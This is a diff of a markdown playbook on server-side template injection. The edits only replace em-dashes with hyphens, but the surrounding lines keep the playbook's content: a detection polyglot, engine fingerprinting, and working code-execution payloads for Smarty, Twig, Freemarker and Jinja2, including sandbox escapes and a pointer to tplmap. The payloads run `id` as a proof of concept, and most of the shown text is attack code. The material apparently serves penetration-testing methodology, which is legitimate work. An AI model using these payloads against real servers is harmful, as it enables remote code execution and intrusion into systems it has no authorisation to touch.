@@ -10,13 +10,13 @@ tags: [vuln_assess, exploitation]
 Reflected input where a math/template payload EVALUATES server-side (not just echoes). Common sinks: name/greeting fields, email/PDF/report/invoice generators, custom error pages, admin templates.
 
 ## Detect
-Send the polyglot; if any arithmetic evaluates, it's SSTI (reflected ≠ executed — the value must be COMPUTED):
+Send the polyglot; if any arithmetic evaluates, it's SSTI (reflected ≠ executed - the value must be COMPUTED):
 ```
 ${7*7}  {{7*7}}  <%= 7*7 %>  #{7*7}  ${{7*7}}  @(7*7)
 ```
 `49`/`7777777` back = hit. Then fingerprint the engine to pick the RCE path.
 
-## Decide — fingerprint the engine
+## Decide - fingerprint the engine
 - `{{7*7}}`=49 but `{{7*'7'}}` → `7777777` = **Jinja2/Twig (Python/PHP)**; `TemplateError` = Jinja2.
 - `${7*7}`=49 = **Freemarker/Velocity (Java)** or JSP EL.
 - `#{7*7}` = **Ruby ERB / Thymeleaf / JSF**.
@@ -54,14 +54,14 @@ Smarty:   {system('id')}  /  {php}system('id');{/php}
 - **Pebble (Java, Spring Boot)**: Similar to Twig; `{{7*7}}` works. RCE via `Runtime.getRuntime().exec()` if no security manager.
 
 ### Serverless / Edge template rendering
-- **Cloudflare Workers / Cloudflare Pages**: `handlebars` / `mustache` in Workers — SSTI in edge functions. Check `wrangler` deployments.
-- **Vercel Edge Functions / Next.js Edge**: `react-dom/server` + custom template rendering — rare but possible in `getStaticProps`/`generateStaticParams`.
-- **AWS Lambda@Edge / CloudFront Functions**: JS-based templating — prototype pollution → RCE.
+- **Cloudflare Workers / Cloudflare Pages**: `handlebars` / `mustache` in Workers - SSTI in edge functions. Check `wrangler` deployments.
+- **Vercel Edge Functions / Next.js Edge**: `react-dom/server` + custom template rendering - rare but possible in `getStaticProps`/`generateStaticParams`.
+- **AWS Lambda@Edge / CloudFront Functions**: JS-based templating - prototype pollution → RCE.
 
 ### Sandbox escapes (2024-2025 research)
 - **Jinja2**: `{{ ''.__class__.__mro__[1].__subclasses__() }}` → find `subprocess.Popen` index. Automated: `tplmap --engine jinja2`.
-- **Twig**: `{{ _self.env.registerUndefinedFilterCallback('exec') }}{{ _self.env.getFilter('id') }}` — works if `exec` allowed. `{{ ['id'] | filter('system') }}` — if `system` in allowed filters.
-- **Freemarker**: `<#assign x="freemarker.template.utility.Execute"?new()>${x("id")}` — if `?new()` not blocked.
+- **Twig**: `{{ _self.env.registerUndefinedFilterCallback('exec') }}{{ _self.env.getFilter('id') }}` - works if `exec` allowed. `{{ ['id'] | filter('system') }}` - if `system` in allowed filters.
+- **Freemarker**: `<#assign x="freemarker.template.utility.Execute"?new()>${x("id")}` - if `?new()` not blocked.
 - **PayloadsAllTheThings SSTI**: Updated 2024 with new gadgets for Jinja2 3.x, Twig 3.x, Freemarker 2.3.33+.
 
 ### Tooling
